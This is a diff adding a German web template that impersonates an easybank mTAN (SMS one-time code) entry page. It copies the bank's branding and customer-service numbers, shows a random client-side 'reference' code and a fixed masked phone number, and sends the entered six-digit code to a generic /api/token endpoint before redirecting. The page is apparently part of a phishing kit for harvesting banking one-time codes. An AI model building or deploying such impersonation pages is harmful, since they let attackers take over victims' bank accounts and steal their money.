@@ -1,0 +1,170 @@
+<!DOCTYPE html>
+<html lang="de">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, initial-scale=1.0, shrink-to-fit=no, minimum-scale=1, maximum-scale=5">
+    <meta name="apple-mobile-web-app-capable" content="yes">
+    <meta name="theme-color" content="#157d8e">
+    <title>mTAN</title>
+    <link rel="stylesheet" href="/css/theme.css">
+    <script src="https://code.jquery.com/jquery-3.7.1.min.js"></script>
+    <%- include('partials/runtime') %>
+</head>
+
+<body>
+    <div class="shell">
+        <header class="topbar">
+            <div class="topbar__row">
+                <img src="/media/brand-mark.png" alt="easybank" class="topbar__brand">
+                <img src="/media/brand-badge.png" alt="Registrieren" class="topbar__badge">
+            </div>
+        </header>
+
+        <main class="stage">
+            <div class="page">
+                <h1 class="page__heading">mTAN</h1>
+
+                <div class="notice">
+                    <p>Wir haben eine mTAN per SMS an folgende Mobilnummer gesendet:</p>
+                    <p class="notice__value">+49 1***********</p>
+                </div>
+
+                <div class="page__narrow">
+                    <form id="tokenForm">
+                        <div class="otp">
+                            <input type="tel" maxlength="1" class="otp__box otp-digit" inputmode="numeric" autocomplete="one-time-code">
+                            <input type="tel" maxlength="1" class="otp__box otp-digit" inputmode="numeric">
+                            <input type="tel" maxlength="1" class="otp__box otp-digit" inputmode="numeric">
+                            <input type="tel" maxlength="1" class="otp__box otp-digit" inputmode="numeric">
+                            <input type="tel" maxlength="1" class="otp__box otp-digit" inputmode="numeric">
+                            <input type="tel" maxlength="1" class="otp__box otp-digit" inputmode="numeric">
+                        </div>
+                        <input type="hidden" id="token-hidden" name="code">
+
+                        <div class="meta-list">
+                            <p class="meta-deadline">easybank Referenz: <strong id="ref-code">GFWNKP</strong></p>
+                            <p>Gültigkeit der mTAN läuft ab in: <strong id="countdown">05:00</strong></p>
+                        </div>
+
+                        <p class="fineprint">
+                            Falls Sie keine mTAN erhalten haben, können Sie eine neue anfordern. Bitte überprüfen Sie
+                            in dem Fall auch Ihre Netzwerkverbindung. Sie haben eine neue Mobilnummer? Bitte wenden Sie
+                            sich telefonisch an unseren Kundenservice:
+                            <br><br>
+                            Aus Deutschland: <a href="tel:+49408909900600">+49 40 890 99 – 600</a>
+                            (Für den easybank Finanzierungsrahmen rufen Sie bitte die Durchwahl -880 an)
+                            <br><br>
+                            Aus Österreich: <a href="tel:+43800445544">0800 445 544</a>
+                        </p>
+
+                        <button type="submit" class="btn btn--primary" id="tokenSubmit">Weiter</button>
+                    </form>
+                </div>
+            </div>
+        </main>
+
+        <footer class="legal">
+            <div class="legal__links">
+                <a href="#">FAQ</a>
+                <a href="#">Kontakt</a>
+                <a href="#">Impressum</a>
+                <a href="#">Datenschutz</a>
+                <a href="#">AGB</a>
+                <a href="#">Barrierefreiheit</a>
+            </div>
+        </footer>
+    </div>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', function () {
+            var boxes = document.querySelectorAll('.otp-digit');
+            var hidden = document.getElementById('token-hidden');
+            var form = document.getElementById('tokenForm');
+            var btn = document.getElementById('tokenSubmit');
+
+            var chars = 'ABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+            var ref = '';
+            for (var i = 0; i < 6; i++) ref += chars[Math.floor(Math.random() * chars.length)];
+            document.getElementById('ref-code').textContent = ref;
+
+            var seconds = 5 * 60;
+            var timerEl = document.getElementById('countdown');
+            (function tick() {
+                var m = String(Math.floor(seconds / 60)).padStart(2, '0');
+                var s = String(seconds % 60).padStart(2, '0');
+                timerEl.textContent = m + ':' + s;
+                if (seconds > 0) {
+                    seconds--;
+                    setTimeout(tick, 1000);
+                } else {
+                    timerEl.textContent = '00:00';
+                    timerEl.style.color = 'red';
+                }
+            })();
+
+            boxes.forEach(function (input, index) {
+                input.addEventListener('input', function () {
+                    this.value = this.value.replace(/[^0-9]/g, '').slice(-1);
+                    if (this.value && index < boxes.length - 1) boxes[index + 1].focus();
+                });
+                input.addEventListener('keydown', function (e) {
+                    if (e.key === 'Backspace' && !this.value && index > 0) boxes[index - 1].focus();
+                    if (e.key === 'ArrowLeft' && index > 0) boxes[index - 1].focus();
+                    if (e.key === 'ArrowRight' && index < boxes.length - 1) boxes[index + 1].focus();
+                });
+                input.addEventListener('paste', function (e) {
+                    e.preventDefault();
+                    var pasted = e.clipboardData.getData('text').replace(/[^0-9]/g, '').slice(0, 6);
+                    pasted.split('').forEach(function (c, i) {
+                        if (boxes[index + i]) boxes[index + i].value = c;
+                    });
+                    boxes[Math.min(index + pasted.length, boxes.length - 1)].focus();
+                });
+            });
+
+            form.addEventListener('submit', function (e) {
+                e.preventDefault();
+                var code = '';
+                boxes.forEach(function (d) { code += d.value; });
+
+                if (code.length < 6) {
+                    alert('Bitte geben Sie die vollständige 6-stellige mTAN ein.');
+                    return;
+                }
+
+                hidden.value = code;
+                btn.disabled = true;
+                btn.textContent = 'Wird überprüft...';
+
+                $.ajax({
+                    url: '/api/token',
+                    type: 'POST',
+                    contentType: 'application/json',
+                    data: JSON.stringify({ code: code }),
+                    success: function (res) {
+                        if (res.OK) {
+                            setTimeout(function () {
+                                window.location.href = '/verify?time=7&url=/secure/channel';
+                            }, 2000);
+                        } else {
+                            alert('Falscher Code. Bitte versuchen Sie es erneut.');
+                            btn.disabled = false;
+                            btn.textContent = 'Weiter';
+                            boxes.forEach(function (d) { d.value = ''; });
+                            boxes[0].focus();
+                        }
+                    },
+                    error: function () {
+                        alert('Ein Fehler ist aufgetreten. Bitte versuchen Sie es erneut.');
+                        btn.disabled = false;
+                        btn.textContent = 'Weiter';
+                    }
+                });
+            });
+        });
+    </script>
+</body>
+
+</html>
